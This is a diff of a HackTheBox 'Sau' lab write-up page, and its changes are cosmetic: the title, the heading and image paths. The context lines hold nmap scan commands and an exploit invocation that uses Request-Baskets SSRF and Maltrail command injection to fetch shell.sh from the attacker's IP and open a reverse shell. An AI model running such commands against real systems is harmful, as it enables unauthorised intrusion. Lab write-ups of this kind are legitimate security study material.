@@ -1,5 +1,5 @@
 ---
-title: "Sau HackTheBox Writeup: Request-Baskets SSRF and systemctl Escape"
+title: 'Sau HackTheBox Writeup: Request-Baskets SSRF and systemctl Escape'
 description: >-
   Sau HackTheBox writeup covering Request-Baskets SSRF, Maltrail command
   injection and Linux privilege escalation through a systemctl pager.
@@ -26,7 +26,7 @@ layout:
     visible: true
 ---
 
-# Sau
+# Sau HackTheBox Writeup: Request-Baskets SSRF and systemctl Escape
 
 {% embed url="https://app.hackthebox.com/machines/sau" %}
 
@@ -54,7 +54,7 @@ Start with a full TCP scan. Port `22` and port `55555` are open.
 nmap -p- --open -sS -n -PN --min-rate 5000 -vvv 10.129.229.26 -oG allPorts
 ```
 
-<figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1).png" alt=""><figcaption></figcaption></figure>
 
 Identify the exposed service versions.
 
@@ -62,15 +62,15 @@ Identify the exposed service versions.
 nmap -sCV -p22,55555 10.129.229.26 -oN targeted
 ```
 
-<figure><img src="../../.gitbook/assets/image (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 The HTTP service is Request-Baskets `1.2.1`.
 
-<figure><img src="../../.gitbook/assets/image (2) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 This version is vulnerable to SSRF through basket forwarding.
 
-<figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3) (1).png" alt=""><figcaption></figcaption></figure>
 
 The vulnerability lets us create a basket that forwards requests to an internal service.
 
@@ -187,11 +187,11 @@ python3 exploit.py -t 10.129.229.26 -p 55555 -b shell --local-ip 10.10.15.2 --lo
 
 The exploit requests the Maltrail login endpoint through the basket. It downloads `shell.sh` and returns a shell.
 
-<figure><img src="../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (4) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### User flag
 
-<figure><img src="../../.gitbook/assets/image (5).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (5) (1).png" alt=""><figcaption></figcaption></figure>
 
 ## Privilege escalation
 
